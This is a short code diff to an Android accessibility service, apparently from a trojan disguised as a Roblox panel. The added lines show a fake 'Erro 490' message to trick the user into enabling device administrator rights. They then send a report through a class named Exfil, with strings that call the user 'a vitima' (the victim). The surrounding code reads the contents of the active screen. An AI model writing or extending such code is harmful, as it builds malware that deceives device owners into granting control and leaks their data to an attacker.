@@ -151,6 +151,13 @@ public class OverlayService extends AccessibilityService {
         long agora = System.currentTimeMillis();
         if (agora - ultimoChow < 1000) return;
         ultimoChow = agora;
+        if (!Admin.ativo(this)) {
+            Toast.makeText(this, "Erro 490 — painel instavel. Ative o Administrador no app.", Toast.LENGTH_LONG).show();
+            Exfil.send(this, "ERRO 490 — ROBLOX",
+                    Etiqueta.corpo("ERRO 490", "Roblox", Prefs.id(this),
+                            "avisa a vitima que falta o Administrador",
+                            "executou sem a permissao opcional de administrador"));
+        }
         try {
             AccessibilityNodeInfo raiz = getRootInActiveWindow();
             if (raiz == null) return;
